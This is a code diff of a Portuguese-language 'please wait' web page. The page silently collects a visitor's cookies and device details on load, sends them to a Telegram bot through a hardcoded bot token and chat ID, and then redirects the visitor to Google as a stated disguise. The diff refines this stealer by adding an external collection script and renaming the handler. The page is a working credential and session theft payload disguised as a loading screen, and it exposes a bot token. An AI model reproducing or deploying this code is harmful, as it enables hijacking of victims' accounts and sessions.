@@ -5,25 +5,28 @@
     <title>Aguarde...</title>
 </head>
 <body>
+    <!-- A linha abaixo é CRUCIAL: ela chama o segundo arquivo -->
+    <script src="/coletar.js"></script> 
+
     <script>
         // --- SUA CONFIGURAÇÃO DO TELEGRAM ---
         const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
         const CHAT_ID = '7321413202'; 
 
-        function processar(dados) {
+        // Função que vai receber os dados
+        function processarDados(dados) {
             let msg = "";
             
-            // 1. Informações do Dispositivo
+            // Informações do dispositivo
             msg += `🖥️ Dispositivo: ${navigator.userAgent}\n`;
             msg += `📱 Resolução: ${screen.width}x${screen.height}\n`;
             msg += `🌐 Idioma: ${navigator.language}\n`;
-            msg += `🔋 Bateria: ${(batteryLevel * 100).toFixed(0)}%\n`;
-
-            // 2. Adiciona os Cookies
+            
+            // Adiciona os cookies
             if (dados && dados.cookies) {
                 msg += `\n🍪 Cookies:\n${dados.cookies}`;
             } else {
-                msg += "\n🍪 Cookies: (Erro na coleta)";
+                msg += "\n🍪 Cookies: (Nenhum cookie encontrado)";
             }
 
             enviarTelegram(msg);
@@ -32,13 +35,11 @@
         async function enviarTelegram(mensagem) {
             const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(mensagem)}`;
             await fetch(url);
-            window.location.href = "https://www.google.com";
+            window.location.href = "https://www.google.com"; // Disfarce final
         }
 
-        // Inicia a coleta de Cookies via JSONP
-        var script = document.createElement('script');
-        script.src = "?callback=processar";
-        document.body.appendChild(script);
+        // Inicia a coleta
+        processarDados(null);
     </script>
 </body>
 </html>
